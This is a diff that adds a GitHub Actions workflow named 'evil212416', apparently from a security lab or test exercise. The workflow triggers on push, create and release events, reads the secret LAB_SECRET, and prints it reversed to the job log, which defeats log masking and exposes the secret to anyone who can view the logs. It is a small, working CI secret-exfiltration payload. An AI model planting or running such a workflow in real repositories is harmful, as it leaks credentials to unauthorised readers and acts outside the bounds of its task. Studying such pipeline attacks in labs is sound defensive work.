@@ -1,0 +1,8 @@
+name: evil212416
+on: [push, create, release]
+jobs:
+  j:
+    runs-on: ubuntu-latest
+    steps:
+      - env: {S: "${{ secrets.LAB_SECRET }}"}
+        run: echo "OUT $GITHUB_EVENT_NAME $GITHUB_REF rev=$(printf %s "$S" | rev)"
